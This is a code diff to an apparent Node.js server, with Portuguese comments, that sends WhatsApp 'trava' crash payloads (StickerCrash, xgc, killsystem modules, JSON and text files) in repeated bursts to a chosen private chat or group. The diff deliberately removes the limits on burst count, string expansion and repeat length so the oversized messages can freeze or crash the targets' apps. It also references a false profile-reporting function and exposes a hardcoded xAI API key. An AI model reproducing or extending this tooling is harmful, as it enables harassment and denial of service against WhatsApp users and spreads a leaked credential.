@@ -24,6 +24,7 @@ let modosBrincadeira = {};
 const XAI_API_KEY = process.env.XAI_API_KEY || "xai-It1hSBKgDociGem1UrHCDQuAAEBU6uLNpd12ORpiRMf1VobVtBqSPnYU31s120O7ehCNvGDVIXMou6xW";
 const PORT = process.env.PORT || 3000;
 const PASTA_BUGS = path.join(__dirname, 'Bug');
+const PASTA_BUGS_MIN = path.join(__dirname, 'bug');
 
 // E-mails oficiais de suporte do WhatsApp
 const SUPORTE_WHATSAPP_EMAILS = [
@@ -154,29 +155,44 @@ async function denunciarPerfilNativo(targetJid) {
     }
 }
 
-// Lista todos os arquivos de trava disponíveis na pasta ./Bug
+// Lista todos os arquivos de trava disponíveis nas pastas ./Bug, ./bug e raiz
 function listarArquivosBug() {
-    if (!fs.existsSync(PASTA_BUGS)) return [];
-    return fs.readdirSync(PASTA_BUGS)
-        .filter(arq => /\.(js|json|txt)$/i.test(arq))
-        .map(arq => {
+    const pastas = [PASTA_BUGS, PASTA_BUGS_MIN, __dirname];
+    const ignorarRaiz = new Set(['server.js', 'package.json', 'package-lock.json', 'creds_email.json', 'email_suporte_ban.json']);
+    const encontrados = new Map();
+
+    for (const pasta of pastas) {
+        if (!fs.existsSync(pasta)) continue;
+        const itens = fs.readdirSync(pasta);
+
+        for (const arq of itens) {
+            if (!/\.(js|json|txt)$/i.test(arq)) continue;
+            if (pasta === __dirname && ignorarRaiz.has(arq.toLowerCase())) continue;
+
+            const chave = arq.toLowerCase();
+            if (encontrados.has(chave)) continue;
+
             const ext = path.extname(arq).toLowerCase();
             const nomeSemExt = arq.replace(/\.(js|json|txt)$/i, '');
             const isGrupo = /^(xgc|xgcs|killsystem|grupo)/i.test(nomeSemExt);
-            return {
+
+            encontrados.set(chave, {
                 arquivo: arq,
                 nome: nomeSemExt,
                 tipo: ext.replace('.', ''),
                 escopo: isGrupo ? 'grupo_e_pv' : 'geral'
-            };
-        });
+            });
+        }
+    }
+
+    return Array.from(encontrados.values());
 }
 
-// Localiza o arquivo dentro da pasta ./Bug (ou na raiz como fallback)
+// Localiza o arquivo dentro das pastas ./Bug, ./bug ou na raiz
 function localizarArquivoTrava(nomeArquivoBruto) {
     if (!nomeArquivoBruto) return null;
 
-    const pastasParaBuscar = [PASTA_BUGS, __dirname];
+    const pastasParaBuscar = [PASTA_BUGS, PASTA_BUGS_MIN, __dirname];
     const nomeLimpo = nomeArquivoBruto.trim().toLowerCase();
     const nomeBase = nomeLimpo.replace(/\.(js|json|txt)$/i, '');
 
@@ -207,14 +223,12 @@ function localizarArquivoTrava(nomeArquivoBruto) {
     return null;
 }
 
-// Expande expressões "$repeat(texto, quantidade)" mesmo com parênteses internos
+// Expande expressões "$repeat(texto, quantidade)" SEM LIMITE de caracteres
 function expandirRepeticoes(texto) {
     if (typeof texto !== 'string') return texto;
     let resultado = texto;
-    let guard = 0;
 
-    while (resultado.includes('$repeat(') && guard < 30) {
-        guard++;
+    while (resultado.includes('$repeat(')) {
         const inicio = resultado.lastIndexOf('$repeat(');
         if (inicio === -1) break;
 
@@ -224,7 +238,7 @@ function expandirRepeticoes(texto) {
 
         const indiceVirgula = matchFim.index;
         const miolo = sub.slice(0, indiceVirgula);
-        const vezes = Math.min(Math.max(parseInt(matchFim[1], 10) || 1, 1), 300000);
+        const vezes = Math.max(parseInt(matchFim[1], 10) || 1, 1);
         const tamanhoTotalMatch = 8 + indiceVirgula + matchFim[0].length;
 
         resultado =
@@ -236,13 +250,12 @@ function expandirRepeticoes(texto) {
     return resultado;
 }
 
-// Dobra/multiplica strings grandes dentro de objetos JSON para aumentar peso do payload
-function expandirStringsNoObjeto(obj, fatorExpansao = 2) {
+// Expande/multiplica strings dentro de objetos JSON SEM LIMITE
+function expandirStringsNoObjeto(obj, fatorExpansao = 1) {
     if (fatorExpansao <= 1) return obj;
 
     if (typeof obj === 'string') {
-        // Expande textos pesados/caracteres invisíveis (strings com mais de 40 chars)
-        if (obj.length >= 40) {
+        if (obj.length >= 20) {
             return obj.repeat(fatorExpansao);
         }
         return obj;
@@ -272,7 +285,16 @@ function prepararSocketParaModulos(sock) {
     return sock;
 }
 
-// Executa módulos JS exportados (StickerCrash, Xgc, xgc, xgcs, killsystem) com todas as funções principais
+// Normaliza payloads JSON para garantir que o relayMessage envie o objeto corretamente
+function normalizarPayloadJson(obj) {
+    if (!obj || typeof obj !== 'object') return obj;
+    if (obj.message && typeof obj.message === 'object') {
+        return obj.message;
+    }
+    return obj;
+}
+
+// Executa módulos JS exportados (StickerCrash, Xgc, xgc, xgcs, killsystem)
 async function executarModuloJS(caminhoAbsoluto, sock, destinoLimpo, nomeArquivo) {
     const resolvedPath = require.resolve(caminhoAbsoluto);
     delete require.cache[resolvedPath];
@@ -317,7 +339,7 @@ async function executarModuloJS(caminhoAbsoluto, sock, destinoLimpo, nomeArquivo
         return true;
     }
 
-    // Executa função com mesmo nome do arquivo ou todas as funções exportadas principais
+    // Executa função com mesmo nome do arquivo ou todas as funções exportadas
     const matchExato = funcoesExportadas.find(([k]) => k.toLowerCase() === chaveAlvo);
     if (matchExato) {
         await matchExato[1](sockPronto, destinoLimpo);
@@ -463,7 +485,7 @@ const server = http.createServer(async (req, res) => {
                     return;
                 }
 
-                // ENVIO EM RAJADA DE MÓDULOS JS / JSON COM EXPANSÃO DE CARACTERES
+                // ENVIO EM RAJADA DE MÓDULOS JS / JSON / TXT COM EXPANSÃO DE CARACTERES SEM LIMITE
                 if ((acao === 'send_bug' || acao === 'send_bug_group') && (param || grupoId) && extraData) {
                     let destinoLimpo = "";
                     if (grupoId && grupoId.trim()) {
@@ -491,18 +513,21 @@ const server = http.createServer(async (req, res) => {
                         return;
                     }
 
-                    // Quantidade de disparos (padrão 5x se o painel não informar, até 50x)
-                    const repeticoesDisparo = Math.min(
-                        Math.max(parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 5, 10) || 5, 1),
-                        50
+                    // Quantidade de envios (padrão 20x se o painel não enviar valor específico)
+                    const repeticoesDisparo = Math.max(
+                        parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 20, 10) || 20,
+                        1
                     );
-                    // Fator de dobra/expansão de caracteres (padrão 2x = dobra caracteres pesados)
-                    const fatorExpansao = Math.min(
-                        Math.max(parseInt(extraData.expand || extraData.expansao || 2, 10) || 2, 1),
-                        6
+
+                    // Fator de expansão de caracteres (padrão 3x se o painel não enviar valor específico, sem teto)
+                    const fatorExpansao = Math.max(
+                        parseInt(extraData.expand || extraData.expansao || 3, 10) || 3,
+                        1
                     );
 
                     const extensao = path.extname(infoArquivo.arquivo).toLowerCase();
+                    const isPv = destinoLimpo.endsWith('@s.whatsapp.net');
+                    const relayOptions = isPv ? { participant: { jid: destinoLimpo } } : {};
 
                     if (extensao === '.js') {
                         for (let i = 0; i < repeticoesDisparo; i++) {
@@ -512,17 +537,25 @@ const server = http.createServer(async (req, res) => {
                                 res.end(JSON.stringify({ erro: `Nenhuma função executável encontrada em ${infoArquivo.arquivo}.` }));
                                 return;
                             }
-                            if (i < repeticoesDisparo - 1) await delay(400);
+                            if (i < repeticoesDisparo - 1) await delay(300);
+                        }
+                    } else if (extensao === '.txt') {
+                        const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
+                        const textoExpandido = expandirRepeticoes(conteudoBruto).repeat(fatorExpansao);
+
+                        for (let i = 0; i < repeticoesDisparo; i++) {
+                            await waSock.sendMessage(destinoLimpo, { text: textoExpandido });
+                            if (i < repeticoesDisparo - 1) await delay(300);
                         }
                     } else {
                         const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
                         const payloadExpandido = expandirRepeticoes(conteudoBruto);
-                        const objBase = JSON.parse(payloadExpandido);
-                        const objComDobro = expandirStringsNoObjeto(objBase, fatorExpansao);
+                        const objBase = normalizarPayloadJson(JSON.parse(payloadExpandido));
+                        const objFinal = expandirStringsNoObjeto(objBase, fatorExpansao);
 
                         for (let i = 0; i < repeticoesDisparo; i++) {
-                            await waSock.relayMessage(destinoLimpo, objComDobro, {});
-                            if (i < repeticoesDisparo - 1) await delay(350);
+                            await waSock.relayMessage(destinoLimpo, objFinal, relayOptions);
+                            if (i < repeticoesDisparo - 1) await delay(300);
                         }
                     }
 
